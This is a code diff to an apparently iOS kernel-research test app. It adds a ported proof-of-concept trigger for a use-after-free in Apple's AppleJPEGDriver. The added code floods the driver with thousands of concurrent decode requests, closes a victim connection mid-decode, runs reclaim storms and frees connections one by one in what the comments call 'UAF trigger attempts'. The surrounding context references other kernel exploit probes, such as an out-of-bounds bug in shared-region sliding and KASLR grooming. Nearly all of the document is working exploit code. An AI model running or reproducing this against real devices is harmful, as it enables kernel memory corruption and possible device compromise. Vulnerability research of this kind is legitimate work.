@@ -3,6 +3,7 @@
 #import <UIKit/UIKit.h>
 #import <Foundation/Foundation.h>
 #import <IOKit/IOKitLib.h>
+#import <IOSurface/IOSurfaceRef.h>
 #include <unistd.h>
 #include <mach/mach.h>
 #include <mach/mach_host.h>
@@ -1515,6 +1516,318 @@ static void mcast_stress(void)
     printf("[i] 43654x: in_mcast stress done\n");
 }
 
+// ===== AppleJPEGDriver deferred UAF (hidgate-poc jpegclose7 port) =====
+// kext unchanged 18.7.8->18.7.10. timeout-free skips dequeue -> stale node
+// in per-codec vector -> later walk = UAF. Ported with printf logging.
+
+typedef struct __attribute__((packed)) {
+    uint32_t sourceID;
+    uint32_t field_04;
+    uint32_t destID;
+    uint32_t field_0C;
+    uint32_t field_10;
+    uint32_t width;
+    uint32_t height;
+    uint32_t field_1C;
+    uint8_t  flags;
+    uint8_t  pad_21[3];
+    uint32_t xOffset;
+    uint32_t yOffset;
+    uint32_t subsampling;
+    uint64_t asyncToken;
+    uint64_t asyncToken2;
+    uint64_t field_40;
+    uint32_t codecID;
+    uint32_t outWidth;
+    uint32_t outHeight;
+    uint32_t field_54;
+} AJPEGStruct;
+
+static volatile int g_jpeg_stop = 0;
+#define JPEG_MAX_RECLAIM 32
+static io_connect_t g_jpeg_reclaim[JPEG_MAX_RECLAIM];
+static volatile int g_jpeg_reclaim_count = 0;
+
+static io_service_t jpeg_find_service(void)
+{
+    io_iterator_t iter = 0;
+    if (IOServiceGetMatchingServices(kIOMainPortDefault,
+            IOServiceMatching("AppleJPEGDriver"), &iter) != KERN_SUCCESS || !iter)
+        return 0;
+    io_service_t svc = IOIteratorNext(iter);
+    IOObjectRelease(iter);
+    return svc;
+}
+
+static NSData *jpeg_make_data(uint32_t w, uint32_t h)
+{
+    UIGraphicsBeginImageContext(CGSizeMake(w, h));
+    [[UIColor redColor] setFill];
+    UIRectFill(CGRectMake(0, 0, w, h));
+    [[UIColor blueColor] setFill];
+    UIRectFill(CGRectMake(0, 0, w / 2, h / 2));
+    UIImage *img = UIGraphicsGetImageFromCurrentImageContext();
+    UIGraphicsEndImageContext();
+    return UIImageJPEGRepresentation(img, 0.9);
+}
+
+static IOSurfaceRef jpeg_src_surface(NSData *jpegData)
+{
+    size_t len = jpegData.length;
+    size_t allocLen = (len + 0x3FFF) & ~0x3FFFUL;
+    NSDictionary *props = @{
+        (id)kIOSurfaceWidth: @(allocLen),
+        (id)kIOSurfaceHeight: @1,
+        (id)kIOSurfaceBytesPerElement: @1,
+        (id)kIOSurfacePixelFormat: @0x20202020,
+    };
+    IOSurfaceRef surf = IOSurfaceCreate((__bridge CFDictionaryRef)props);
+    if (!surf) return NULL;
+    IOSurfaceLock(surf, 0, NULL);
+    memcpy(IOSurfaceGetBaseAddress(surf), jpegData.bytes, jpegData.length);
+    IOSurfaceUnlock(surf, 0, NULL);
+    return surf;
+}
+
+static IOSurfaceRef jpeg_dst_surface(uint32_t w, uint32_t h)
+{
+    NSDictionary *props = @{
+        (id)kIOSurfaceWidth: @(w),
+        (id)kIOSurfaceHeight: @(h),
+        (id)kIOSurfaceBytesPerElement: @4,
+        (id)kIOSurfacePixelFormat: @0x42475241,
+    };
+    return IOSurfaceCreate((__bridge CFDictionaryRef)props);
+}
+
+static void jpeg_fill(AJPEGStruct *in, uint32_t srcID, uint32_t dstID,
+                      uint32_t w, uint32_t h, uint8_t flags, uint64_t token, uint32_t codecID)
+{
+    memset(in, 0, sizeof(*in));
+    in->sourceID = srcID;
+    in->field_04 = w * h;
+    in->destID = dstID;
+    in->field_0C = w * h * 4;
+    in->width = w;
+    in->height = h;
+    in->outWidth = w;
+    in->outHeight = h;
+    in->subsampling = 3;
+    in->flags = flags;
+    in->asyncToken = token;
+    in->codecID = codecID;
+}
+
+static int jpeg_submit(io_connect_t conn, uint32_t srcID, uint32_t dstID,
+                       uint32_t w, uint32_t h, int count, uint64_t tokenBase,
+                       uint8_t flags, uint32_t codecID)
+{
+    int submitted = 0;
+    for (int j = 0; j < count && !g_jpeg_stop; j++) {
+        AJPEGStruct input, output = {0};
+        jpeg_fill(&input, srcID, dstID, w, h, flags, tokenBase + j, codecID);
+        size_t outSize = sizeof(output);
+        kern_return_t kr = IOConnectCallStructMethod(conn, 1, &input, sizeof(input),
+                                                    &output, &outSize);
+        if (kr != KERN_SUCCESS) break;
+        submitted++;
+    }
+    return submitted;
+}
+
+static void jpeg_probe_call(io_connect_t conn, uint32_t srcID, uint32_t dstID,
+                            uint32_t w, uint32_t h, const char *tag)
+{
+    AJPEGStruct input, output = {0};
+    jpeg_fill(&input, srcID, dstID, w, h, 0, 0, 0);
+    size_t outSize = sizeof(output);
+    CFTimeInterval t0 = CFAbsoluteTimeGetCurrent();
+    kern_return_t kr = IOConnectCallStructMethod(conn, 1, &input, sizeof(input),
+                                                &output, &outSize);
+    printf("[i] 20687: %s kr=%#x dt=%.3fs\n", tag, kr, CFAbsoluteTimeGetCurrent() - t0);
+}
+
+static void jpeg_uaf_probe(void)
+{
+    printf("[i] 20687: AppleJPEGDriver UAF probe start\n");
+    io_service_t svc = jpeg_find_service();
+    if (!svc) { printf("[i] 20687: service not found\n"); return; }
+    printf("[i] 20687: service=%#x\n", svc);
+
+    const uint32_t W = 2048, H = 2048;
+    NSData *jpegData = jpeg_make_data(W, H);
+    IOSurfaceRef src = jpeg_src_surface(jpegData);
+    IOSurfaceRef dst = jpeg_dst_surface(W, H);
+    printf("[i] 20687: jpeg=%lu src=%p dst=%p\n",
+           (unsigned long)jpegData.length, src, dst);
+    if (!src || !dst) {
+        if (src) CFRelease(src);
+        if (dst) CFRelease(dst);
+        IOObjectRelease(svc);
+        return;
+    }
+    uint32_t srcID = IOSurfaceGetID(src);
+    uint32_t dstID = IOSurfaceGetID(dst);
+    printf("[i] 20687: srcID=%u dstID=%u\n", srcID, dstID);
+
+    // reachability: open + tiny sync decode
+    io_connect_t probe0 = 0;
+    kern_return_t okr = IOServiceOpen(svc, mach_task_self(), 0, &probe0);
+    printf("[i] 20687: open kr=%#x conn=%#x\n", okr, probe0);
+    if (okr != KERN_SUCCESS || !probe0) {
+        IOObjectRelease(svc); CFRelease(src); CFRelease(dst);
+        return;
+    }
+    jpeg_probe_call(probe0, srcID, dstID, 64, 64, "reach-sync64");
+
+    // prime: leak client state
+    int n = jpeg_submit(probe0, srcID, dstID, W, H, 5, 0x11110000, 0, 0);
+    printf("[i] 20687: prime submitted=%d\n", n);
+    IOServiceClose(probe0);
+    usleep(300000);
+
+    // mass stall: 8x60 conns x 8 reqs (~3840 in-flight decodes)
+    const int STHREADS = 8, SITERS = 60, SREQS = 8;
+    __block int32_t sConn = 0, sReq = 0, sFail = 0;
+    printf("[i] 20687: mass stall start %dx%dx%d\n", STHREADS, SITERS, SREQS);
+    dispatch_group_t sgroup = dispatch_group_create();
+    for (int t = 0; t < STHREADS; t++) {
+        dispatch_group_async(sgroup, dispatch_get_global_queue(QOS_CLASS_USER_INITIATED, 0), ^{
+            for (int i = 0; i < SITERS && !g_jpeg_stop; i++) {
+                io_connect_t mc = 0;
+                if (IOServiceOpen(svc, mach_task_self(), 0, &mc) != KERN_SUCCESS || !mc) {
+                    __sync_fetch_and_add(&sFail, 1); continue;
+                }
+                int cnt = jpeg_submit(mc, srcID, dstID, W, H, SREQS,
+                                      0x31310000 + (t << 8) + i, 0, 0);
+                if (cnt < SREQS) __sync_fetch_and_add(&sFail, 1);
+                IOServiceClose(mc);
+                __sync_fetch_and_add(&sReq, cnt);
+                __sync_fetch_and_add(&sConn, 1);
+            }
+        });
+    }
+    dispatch_group_wait(sgroup, dispatch_time(DISPATCH_TIME_NOW, 120 * NSEC_PER_SEC));
+    printf("[i] 20687: mass stall done conn=%d req=%d fail=%d\n", sConn, sReq, sFail);
+    usleep(1000000);
+
+    // early reclaim storm (stays in flight)
+    memset(g_jpeg_reclaim, 0, sizeof(g_jpeg_reclaim));
+    g_jpeg_reclaim_count = 0;
+    const int ETHREADS = 8, EREQS = 5;
+    printf("[i] 20687: early reclaim start\n");
+    dispatch_group_t eg = dispatch_group_create();
+    for (int t = 0; t < ETHREADS; t++) {
+        dispatch_group_async(eg, dispatch_get_global_queue(QOS_CLASS_USER_INITIATED, 0), ^{
+            io_connect_t c = 0;
+            if (IOServiceOpen(svc, mach_task_self(), 0, &c) != KERN_SUCCESS || !c) return;
+            int cnt = jpeg_submit(c, srcID, dstID, W, H, EREQS,
+                                  0x51510000 + (t << 8), 0, t & 3);
+            int idx = __sync_fetch_and_add(&g_jpeg_reclaim_count, 1);
+            if (idx < JPEG_MAX_RECLAIM) g_jpeg_reclaim[idx] = c;
+            printf("[i] 20687: reclaim[%d] conn=%#x submitted=%d\n", t, c, cnt);
+        });
+    }
+    dispatch_group_wait(eg, dispatch_time(DISPATCH_TIME_NOW, 10 * NSEC_PER_SEC));
+    printf("[i] 20687: early reclaim done conns=%d\n", g_jpeg_reclaim_count);
+    usleep(100000);
+
+    // victim: sync decode in flight + close -> terminatePhase1 -> timeout free
+    io_connect_t victim = 0;
+    kern_return_t vor = IOServiceOpen(svc, mach_task_self(), 0, &victim);
+    printf("[i] 20687: victim open kr=%#x conn=%#x\n", vor, victim);
+    if (vor == KERN_SUCCESS && victim) {
+        __block kern_return_t syncKr = 0xdead;
+        __block CFTimeInterval syncDt = 0;
+        dispatch_group_t vg = dispatch_group_create();
+        dispatch_group_async(vg, dispatch_get_global_queue(QOS_CLASS_USER_INITIATED, 0), ^{
+            AJPEGStruct input, output = {0};
+            jpeg_fill(&input, srcID, dstID, W, H, 0, 0, 0);
+            size_t outSize = sizeof(output);
+            CFTimeInterval t0 = CFAbsoluteTimeGetCurrent();
+            syncKr = IOConnectCallStructMethod(victim, 1, &input, sizeof(input),
+                                               &output, &outSize);
+            syncDt = CFAbsoluteTimeGetCurrent() - t0;
+            printf("[i] 20687: victim sync kr=%#x dt=%.3fs\n", syncKr, syncDt);
+        });
+        usleep(100000);
+        dispatch_group_async(vg, dispatch_get_global_queue(QOS_CLASS_USER_INITIATED, 0), ^{
+            printf("[i] 20687: closing victim during sync\n");
+            kern_return_t cr = IOServiceClose(victim);
+            printf("[i] 20687: victim close kr=%#x\n", cr);
+        });
+        dispatch_group_wait(vg, dispatch_time(DISPATCH_TIME_NOW, 20 * NSEC_PER_SEC));
+        printf("[i] 20687: close-during-sync done kr=%#x dt=%.3fs\n", syncKr, syncDt);
+    }
+
+    // post-victim reclaim storm
+    const int RTHREADS = 8, RREQS = 5;
+    printf("[i] 20687: reclaim storm2 start\n");
+    dispatch_group_t rg = dispatch_group_create();
+    for (int t = 0; t < RTHREADS; t++) {
+        dispatch_group_async(rg, dispatch_get_global_queue(QOS_CLASS_USER_INITIATED, 0), ^{
+            io_connect_t c = 0;
+            if (IOServiceOpen(svc, mach_task_self(), 0, &c) != KERN_SUCCESS || !c) return;
+            int cnt = jpeg_submit(c, srcID, dstID, W, H, RREQS,
+                                  0x71710000 + (t << 8), 0, t & 3);
+            int idx = __sync_fetch_and_add(&g_jpeg_reclaim_count, 1);
+            if (idx < JPEG_MAX_RECLAIM) g_jpeg_reclaim[idx] = c;
+            printf("[i] 20687: reclaim2[%d] conn=%#x submitted=%d\n", t, c, cnt);
+        });
+    }
+    dispatch_group_wait(rg, dispatch_time(DISPATCH_TIME_NOW, 10 * NSEC_PER_SEC));
+    printf("[i] 20687: reclaim storm2 done conns=%d\n", g_jpeg_reclaim_count);
+    usleep(50000);
+
+    // probe rounds while reclaim in flight
+    for (int round = 0; round < 3; round++) {
+        io_connect_t p = 0;
+        kern_return_t por = IOServiceOpen(svc, mach_task_self(), 0, &p);
+        if (por == KERN_SUCCESS && p) {
+            char tag[32]; snprintf(tag, sizeof(tag), "probe-r%d", round);
+            jpeg_probe_call(p, srcID, dstID, W, H, tag);
+            IOServiceClose(p);
+        } else {
+            printf("[i] 20687: probe-r%d open kr=%#x\n", round, por);
+        }
+        usleep(200000);
+    }
+
+    // free reclaims one by one + probe (UAF trigger attempts)
+    for (int i = 0; i < g_jpeg_reclaim_count && i < JPEG_MAX_RECLAIM; i++) {
+        if (!g_jpeg_reclaim[i]) continue;
+        printf("[i] 20687: free reclaim[%d] conn=%#x\n", i, g_jpeg_reclaim[i]);
+        IOServiceClose(g_jpeg_reclaim[i]);
+        g_jpeg_reclaim[i] = 0;
+        usleep(100000);
+        io_connect_t p = 0;
+        kern_return_t por = IOServiceOpen(svc, mach_task_self(), 0, &p);
+        if (por == KERN_SUCCESS && p) {
+            char tag[32]; snprintf(tag, sizeof(tag), "probe-f%d", i);
+            jpeg_probe_call(p, srcID, dstID, W, H, tag);
+            IOServiceClose(p);
+        }
+        usleep(100000);
+    }
+
+    // keep conns + nudge camera path
+    g_jpeg_stop = 0;
+    printf("[i] 20687: opening camera:// to walk codec queues\n");
+    dispatch_async(dispatch_get_main_queue(), ^{
+        [[UIApplication sharedApplication] openURL:[NSURL URLWithString:@"camera://"]
+                                            options:@{} completionHandler:^(BOOL ok){
+            printf("[i] 20687: camera:// opened=%d\n", ok);
+        }];
+    });
+    sleep(20);
+    g_jpeg_stop = 1;
+    for (int i = 0; i < g_jpeg_reclaim_count && i < JPEG_MAX_RECLAIM; i++) {
+        if (g_jpeg_reclaim[i]) { IOServiceClose(g_jpeg_reclaim[i]); g_jpeg_reclaim[i] = 0; }
+    }
+    CFRelease(src); CFRelease(dst); IOObjectRelease(svc);
+    printf("[i] 20687: UAF probe done\n");
+}
+
 // ===== CVE-2026-43724 DirtySlide: vm_shared_region_slide_page_v5 OOB =====
 // Missing in-page bounds check in the v5 slide walk, reachable via
 // __shared_region_map_and_slide_2_np (syscall 536). Fixed in 18.7.10,
@@ -1683,6 +1996,7 @@ static void ds_probe(void)
         cmsg_leak_test();
         groom_kaslr_probe();
         mcast_stress();
+        jpeg_uaf_probe();
         printf("[i] AVETest: slim sweep finished\n");
     });
 }
